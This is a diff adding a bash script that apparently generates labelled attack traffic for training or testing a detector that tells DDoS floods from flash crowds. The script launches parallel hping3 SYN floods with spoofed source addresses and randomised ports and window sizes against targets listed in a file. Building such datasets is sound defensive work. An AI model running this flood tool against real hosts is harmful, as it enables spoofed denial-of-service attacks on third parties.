@@ -1,0 +1,46 @@
+#!/bin/bash
+# DDoS label. Few sources, moderate rate: on entropy, dominance and rate
+# this reads like a Flash Crowd, not a flood. Every packet randomizes TCP
+# window size and source port per connection, which a real completed HTTP
+# exchange cannot fake the same way (a real stack's window reflects real
+# receive-buffer and congestion state, not a fresh random draw each time).
+# Pair with nat_crowd_dense at a similar rate and source count.
+#
+# Usage: sudo ./fingerprint_chaos [targets_file] [source_ips_file] [duration_s] [pps_per_target]
+
+set -e
+TARGETS_FILE="${1:-/tmp/targets.txt}"
+SOURCES_FILE="${2:-/tmp/source_ips.txt}"
+DURATION="${3:-300}"
+PPS="${4:-40}"
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+mapfile -t ALL_SOURCES < "$SOURCES_FILE"
+SOURCES=("${ALL_SOURCES[@]:0:3}")
+[[ ${#SOURCES[@]} -eq 0 ]] && SOURCES=("${ALL_SOURCES[@]}")
+END=$((SECONDS + DURATION))
+PIDS=()
+
+per_source_us=$(( 1000000 * ${#SOURCES[@]} / (PPS * ${#TARGETS[@]}) ))
+[[ "$per_source_us" -lt 1000 ]] && per_source_us=1000
+
+worker() {
+    local src="$1" dst_ip="$2" dst_port="$3"
+    while [[ $SECONDS -lt $END ]]; do
+        local win=$(( RANDOM % 60000 + 512 ))
+        local sport=$(( RANDOM % 64511 + 1024 ))
+        hping3 -S -p "$dst_port" -a "$src" -s "$sport" -w "$win" --ttl 64 \
+            -c 15 -i "u${per_source_us}" "$dst_ip" >/dev/null 2>&1 || true
+    done
+}
+
+for target in "${TARGETS[@]}"; do
+    for src in "${SOURCES[@]}"; do
+        worker "$src" "${target%%:*}" "${target##*:}" &
+        PIDS+=($!)
+    done
+done
+
+echo "fingerprint_chaos: ${#PIDS[@]} workers across ${#SOURCES[@]} sources, about ${PPS} pps per target, ${DURATION}s"
+wait "${PIDS[@]}" 2>/dev/null || true
+echo "Done."
